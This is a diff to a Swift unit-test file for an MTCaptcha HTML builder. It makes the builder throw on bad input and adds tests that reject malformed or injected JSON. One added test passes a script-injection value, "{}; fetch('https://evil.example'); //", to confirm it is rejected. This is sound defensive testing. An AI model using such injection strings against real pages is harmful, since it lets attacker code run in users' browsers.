@@ -45,13 +45,13 @@ final class MTCaptchaTests: XCTestCase {
         XCTAssertEqual(state.domID, "mtcaptcha-1")
     }
 
-    func testHTMLIncludesSiteKeyAndCallbacks() {
+    func testHTMLIncludesSiteKeyAndCallbacks() throws {
         let config = MTCaptchaConfiguration(
             siteKey: "MTPublic-DemoKey9M",
             domainName: "https://www.example.com",
             action: "login"
         )
-        let html = MTCaptchaHTMLBuilder.makeHTML(configuration: config)
+        let html = try MTCaptchaHTMLBuilder.makeHTML(configuration: config)
         XCTAssertTrue(html.contains("MTPublic-DemoKey9M"))
         XCTAssertTrue(html.contains("\"action\": \"login\""))
         XCTAssertTrue(html.contains("verified-callback"))
@@ -61,9 +61,11 @@ final class MTCaptchaTests: XCTestCase {
         XCTAssertTrue(html.contains("\"loadAnimation\": true"))
         XCTAssertTrue(html.contains("\"lowFrictionInvisible\": \"force-visible\""))
         XCTAssertTrue(html.contains("service.mtcaptcha.com"))
+        XCTAssertTrue(html.contains("service.onerror"))
+        XCTAssertTrue(html.contains("service2.onerror"))
     }
 
-    func testHTMLIncludesExtendedProps() {
+    func testHTMLIncludesExtendedProps() throws {
         let config = MTCaptchaConfiguration(
             siteKey: "MTPublic-DemoKey9M",
             domainName: "https://www.example.com",
@@ -85,7 +87,7 @@ final class MTCaptchaTests: XCTestCase {
             lowFrictionInvisible: "force-invisible",
             autoFormValidate: true
         )
-        let html = MTCaptchaHTMLBuilder.makeHTML(configuration: config)
+        let html = try MTCaptchaHTMLBuilder.makeHTML(configuration: config)
         XCTAssertTrue(html.contains("id=\"login-captcha\""))
         XCTAssertTrue(html.contains("class=\"mtcaptcha my-captcha\""))
         XCTAssertTrue(html.contains("\"lang\": \"en\""))
@@ -104,13 +106,13 @@ final class MTCaptchaTests: XCTestCase {
         XCTAssertTrue(html.contains("\"customStyle\":"))
     }
 
-    func testRegistryDrivesClientConfig() {
+    func testRegistryDrivesClientConfig() throws {
         let config = MTCaptchaConfiguration(
             siteKey: "MTPublic-DemoKey9M",
             domainName: "https://www.example.com",
             action: "login"
         )
-        let entries = MTCaptchaPropRegistry.resolvedClientConfig(for: config)
+        let entries = try MTCaptchaPropRegistry.resolvedClientConfig(for: config)
         let keys = entries.map(\.key)
 
         XCTAssertTrue(keys.contains("sitekey"))
@@ -122,9 +124,8 @@ final class MTCaptchaTests: XCTestCase {
             XCTAssertTrue(keys.contains(callback.configKey))
         }
 
-        let html = MTCaptchaHTMLBuilder.makeHTML(configuration: config)
+        let html = try MTCaptchaHTMLBuilder.makeHTML(configuration: config)
         for prop in MTCaptchaPropRegistry.clientConfigProps {
-            // Defaults or set values must appear when resolve returns non-nil
             if prop.resolve(config) != nil {
                 XCTAssertTrue(html.contains("\"\(prop.configKey)\""), "Missing registry prop \(prop.configKey)")
             }
@@ -138,5 +139,34 @@ final class MTCaptchaTests: XCTestCase {
             XCTAssertTrue(table.contains("`\(prop.name)`"), "Docs missing \(prop.name)")
             XCTAssertTrue(table.contains("`\(prop.configKey)`"), "Docs missing \(prop.configKey)")
         }
+    }
+
+    func testJSONInjectionIsRejected() {
+        let config = MTCaptchaConfiguration(
+            siteKey: "MTPublic-DemoKey9M",
+            domainName: "https://www.example.com",
+            customLangTextJSON: "{}; fetch('https://evil.example'); //"
+        )
+        XCTAssertThrowsError(try MTCaptchaHTMLBuilder.makeHTML(configuration: config))
+    }
+
+    func testMalformedJSONIsRejected() {
+        let config = MTCaptchaConfiguration(
+            siteKey: "MTPublic-DemoKey9M",
+            domainName: "https://www.example.com",
+            customStyleJSON: "{\"cardColor\":}"
+        )
+        XCTAssertThrowsError(try MTCaptchaHTMLBuilder.makeHTML(configuration: config))
+    }
+
+    func testValidJSONIsReserialized() throws {
+        let config = MTCaptchaConfiguration(
+            siteKey: "MTPublic-DemoKey9M",
+            domainName: "https://www.example.com",
+            customStyleJSON: "{\"cardColor\":\"#fff\"}"
+        )
+        let html = try MTCaptchaHTMLBuilder.makeHTML(configuration: config)
+        XCTAssertTrue(html.contains("\"customStyle\": {\"cardColor\":\"#fff\"}"))
+        XCTAssertFalse(html.contains("fetch("))
     }
 }
